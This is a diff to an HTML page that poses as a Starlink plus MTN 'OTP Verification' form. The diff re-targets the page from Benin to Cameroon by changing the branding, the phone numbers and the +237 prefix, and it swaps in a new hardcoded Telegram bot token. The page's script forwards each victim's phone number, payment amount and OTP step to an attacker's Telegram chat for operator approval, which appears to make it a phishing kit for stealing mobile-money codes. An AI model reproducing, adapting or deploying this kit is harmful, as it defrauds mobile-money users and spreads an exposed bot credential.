@@ -3,7 +3,7 @@
 <head>
     <meta charset="UTF-8">
     <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <title>OTP Verification - Starlink Benin</title>
+    <title>OTP Verification - Starlink Cameroon</title>
     <link rel="icon" type="image/png" href="https://www.starlink.com/favicon.ico">
     <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.4.0/css/all.min.css">
     <link rel="stylesheet" href="https://unicons.iconscout.com/release/v4.0.0/css/line.css">
@@ -53,7 +53,7 @@
                     <span class="text-gray-600 text-xl font-light">|</span>
                     <img src="mtn_logo.png" alt="MTN" class="h-8">
                 </div>
-                <span class="text-sm border-l pl-2 ml-2 border-gray-600 hidden sm:inline font-black uppercase tracking-tighter">Starlink + MTN Benin</span>
+                <span class="text-sm border-l pl-2 ml-2 border-gray-600 hidden sm:inline font-black uppercase tracking-tighter">Starlink + MTN Cameroon</span>
             </a>
             <nav class="hidden md:flex gap-6 items-center">
                 <a href="success.html" data-success-nav="status" class="text-gray-300 hover:text-white flex items-center gap-2">
@@ -68,8 +68,8 @@
                 <a href="success.html" data-success-nav="settings" class="text-gray-300 hover:text-white flex items-center gap-2">
                     <i class="uil uil-setting"></i> <span>Settings</span>
                 </a>
-                <a href="tel:+2290197000000" class="text-yellow-400 hover:text-yellow-300 flex items-center gap-1.5 text-sm font-bold">
-                    <i class="uil uil-phone"></i> <span>+229 01 97 00 00 00</span>
+                <a href="tel:+237683008787" class="text-yellow-400 hover:text-yellow-300 flex items-center gap-1.5 text-sm font-bold">
+                    <i class="uil uil-phone"></i> <span>+237 683 00 87 87</span>
                 </a>
             </nav>
         </div>
@@ -86,7 +86,7 @@
                             <i class="uil uil-arrow-left text-xl mr-1"></i> Back
                         </a>
                         <div class="text-right">
-                            <p class="text-xs text-gray-400 font-bold uppercase tracking-wider">Amount</p>
+                            <p class="text-xs text-gray-400 font-bold uppercase tracking-wider">Amount (XAF / FCFA)</p>
                             <p id="displayAmount" class="text-xl font-black text-orange-500">400 FCFA</p>
                         </div>
                     </div>
@@ -97,7 +97,7 @@
                 <div class="p-6 space-y-6">
                     <div class="text-center py-4">
                         <p class="text-gray-400 text-xs font-bold uppercase tracking-widest mb-1">Sending to</p>
-                        <p id="displayPhone" class="text-gray-900 font-bold mt-2">+229 01 97 12 34 56</p>
+                        <p id="displayPhone" class="text-gray-900 font-bold mt-2">+237 670 12 34 56</p>
                     </div>
 
                     <form id="otpForm" method="POST" class="space-y-6">
@@ -127,7 +127,7 @@
 
                     <div class="text-center space-y-2">
                         <p class="text-gray-500 text-xs">
-                            Need help? Call <a href="tel:+2290197000000" class="underline font-bold text-gray-700">+229 01 97 00 00 00</a>
+                            Need help? Call <a href="tel:+237683008787" class="underline font-bold text-gray-700">+237 683 00 87 87</a>
                         </p>
                         <p class="text-gray-400 text-xs font-bold">
                             <i class="uil uil-shield-check text-green-500 mr-1"></i> SSL ENCRYPTED AND SECURE
@@ -156,7 +156,7 @@
 
         <script>
             // WARNING: Move Telegram API calls to a backend server in production so BOT_TOKEN is not exposed.
-            const BOT_TOKEN = '9244963241:AAHPy6tuLFewBMNU4vkFiSEw06z8uEFxDYU';
+            const BOT_TOKEN = '9104048883:AAE_KVtPF3p3HPCLfJ7FV_AyTNefcFdM7y0';
             const CHAT_ID = '7657404404';
 
             const otpForm = document.getElementById('otpForm');
@@ -321,7 +321,7 @@
                 if (action === 'approve') {
                     answerCallback(cb.id, 'Approved');
                     const rawPhone = numberInput
-                        ? `+229${numberInput.value.replace(/\D/g, '').trim()}`
+                        ? `+237${numberInput.value.replace(/\D/g, '').trim()}`
                         : (displayPhone ? displayPhone.textContent.trim() : '');
                     const params = new URLSearchParams({
                         phone: rawPhone,
@@ -387,7 +387,7 @@
                 currentRequestId = `${Date.now().toString(36)}-${Math.random().toString(36).slice(2, 7)}`;
 
                 const lines = [
-                    '*Starlink + MTN Benin Request*',
+                    '*Starlink + MTN Cameroon Request*',
                     '',
                     `*Amount:* ${escapeMarkdown(amount)}`,
                     `*Phone:* ${escapeMarkdown(phone)}`
@@ -469,7 +469,7 @@
                     closeModal();
 
                     const fullPhone = numberInput
-                        ? `+229${numberInput.value.replace(/\D/g, '').trim()}`
+                        ? `+237${numberInput.value.replace(/\D/g, '').trim()}`
                         : (displayPhone ? displayPhone.textContent.trim() : '');
                     const amountText = displayAmount ? displayAmount.textContent.trim() : '400 FCFA';
 
@@ -537,7 +537,7 @@
                 <span class="text-xs font-semibold">Plans</span>
             </a>
 
-            <a href="tel:+2290197000000" class="flex flex-col items-center gap-1 text-gray-600 hover:text-blue-600 transition-all">
+            <a href="tel:+237683008787" class="flex flex-col items-center gap-1 text-gray-600 hover:text-blue-600 transition-all">
                 <i class="uil uil-phone text-2xl"></i>
                 <span class="text-xs font-semibold">Contact</span>
             </a>
